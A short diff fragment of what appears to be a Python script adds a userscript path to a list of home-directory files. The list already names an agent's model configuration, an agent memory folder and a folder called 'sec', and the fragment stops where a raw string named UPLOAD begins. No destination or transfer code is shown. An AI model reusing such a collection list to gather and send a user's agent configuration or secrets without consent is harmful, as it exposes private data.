@@ -57,6 +57,7 @@ PATHS = [  # relative to /
     'home/user/.omo/agent/models.json',
     'home/user/.omo/memory',
     'home/user/sec',
+    'home/user/desktop-plus/github-work.user.js',
 ]
 
 UPLOAD = r'''
